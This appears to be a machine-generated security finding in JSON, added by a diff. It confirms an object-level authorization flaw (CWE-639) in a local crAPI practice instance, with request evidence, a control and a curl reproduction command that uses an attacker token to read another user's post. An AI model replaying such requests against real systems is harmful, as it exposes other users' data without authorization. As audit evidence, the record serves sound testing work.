@@ -1,0 +1,106 @@
+{
+  "kind": "kestrel.finding/1",
+  "id": "ui-65f9fec8",
+  "title": "BOLA: read another user community post",
+  "created_at": "2026-11-25T14:18:49+00:00",
+  "verdict": "CONFIRMED",
+  "asset": {
+    "target": "http://127.0.0.1:8888",
+    "component": "/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM"
+  },
+  "scope": {
+    "program": "crapi-local",
+    "in_scope_hosts": [
+      "127.0.0.1"
+    ],
+    "authorized_by": "reconflow ui",
+    "asserted_at": "2026-11-25T14:18:49+00:00"
+  },
+  "claims": [
+    {
+      "claim": "attacker reads another user's object",
+      "observed": "{\"id\":\"D9GJ5FbRo7CV6hEqBMrbGM\",\"title\":\"selling car\",\"content\":\"contact me\",\"author\":{\"nic"
+    },
+    {
+      "claim": "body is identical to the owner's",
+      "observed": "replay comparison"
+    }
+  ],
+  "evidence": {
+    "requests": [
+      {
+        "role": "owner",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+        "status": 200,
+        "http_exchange_id": "ex-f3884ae261e0",
+        "response_excerpt": "{\"id\":\"D9GJ5FbRo7CV6hEqBMrbGM\",\"title\":\"selling car\",\"content\":\"contact me\",\"author\":{\"nickname\":\"testB\",\"email\":\"testB@gmail.com\",\"vehicleid\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"profile_pic_url\":",
+        "response_sha256": "8454a30bd97ae4b4a51803355b1fa709c871be9ab30601187027634292a64b0a"
+      },
+      {
+        "role": "attacker",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+        "status": 200,
+        "http_exchange_id": "ex-d6791e06c46e",
+        "response_excerpt": "{\"id\":\"D9GJ5FbRo7CV6hEqBMrbGM\",\"title\":\"selling car\",\"content\":\"contact me\",\"author\":{\"nickname\":\"testB\",\"email\":\"testB@gmail.com\",\"vehicleid\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"profile_pic_url\":",
+        "response_sha256": "8454a30bd97ae4b4a51803355b1fa709c871be9ab30601187027634292a64b0a"
+      },
+      {
+        "role": "attacker-replay",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+        "status": 200,
+        "http_exchange_id": "ex-c1369f053295",
+        "response_excerpt": "{\"id\":\"D9GJ5FbRo7CV6hEqBMrbGM\",\"title\":\"selling car\",\"content\":\"contact me\",\"author\":{\"nickname\":\"testB\",\"email\":\"testB@gmail.com\",\"vehicleid\":\"76f4032d-dfe4-4366-a1cd-f98cc5191112\",\"profile_pic_url\":",
+        "response_sha256": "8454a30bd97ae4b4a51803355b1fa709c871be9ab30601187027634292a64b0a"
+      },
+      {
+        "role": "control",
+        "method": "GET",
+        "url": "http://127.0.0.1:8888/community/api/v2/community/posts/U1CM2GzDh4NI9rGvZPbcUN",
+        "status": 400,
+        "http_exchange_id": "ex-2312dd239503",
+        "response_excerpt": "{\"error\":\"mongo: no documents in result\"}\n{\"id\":\"\",\"title\":\"\",\"content\":\"\",\"author\":{\"nickname\":\"\",\"email\":\"\",\"vehicleid\":\"\",\"profile_pic_url\":\"\",\"created_at\":\"0001-01-01T00:00:00Z\"},\"comments\":null,\"",
+        "response_sha256": "6bdf936c34c5dfde752f1cc2d7b277778afe25eb7035535cd7bc63c1dca44c3e"
+      }
+    ],
+    "runtime": [
+      {
+        "command": "http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+        "observed": "HTTP 200 (run 1)"
+      },
+      {
+        "command": "http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+        "observed": "HTTP 200 (run 2)"
+      }
+    ]
+  },
+  "controls": [
+    {
+      "name": "same-shape random id",
+      "expected": "not 200",
+      "observed": "HTTP 400"
+    }
+  ],
+  "reproduction": {
+    "runs": 2,
+    "stability": "2/2",
+    "command": "curl -x http://127.0.0.1:8081 -H 'Authorization: Bearer $ATTACKER' http://127.0.0.1:8888/community/api/v2/community/posts/D9GJ5FbRo7CV6hEqBMrbGM",
+    "steps": [
+      "login as attacker",
+      "GET the victim uuid"
+    ]
+  },
+  "impact": {
+    "data": "object readable across accounts",
+    "who": "any authenticated user",
+    "cwe": "CWE-639",
+    "cvss": "5.3"
+  },
+  "kill_criteria": [
+    "attacker arm not 200",
+    "control arm returns 200"
+  ],
+  "packet_sha256": "9137413a07c0d7e054ad2cdad032b5eaf1a8778d9fe70e327334bf54a1e646f9"
+}
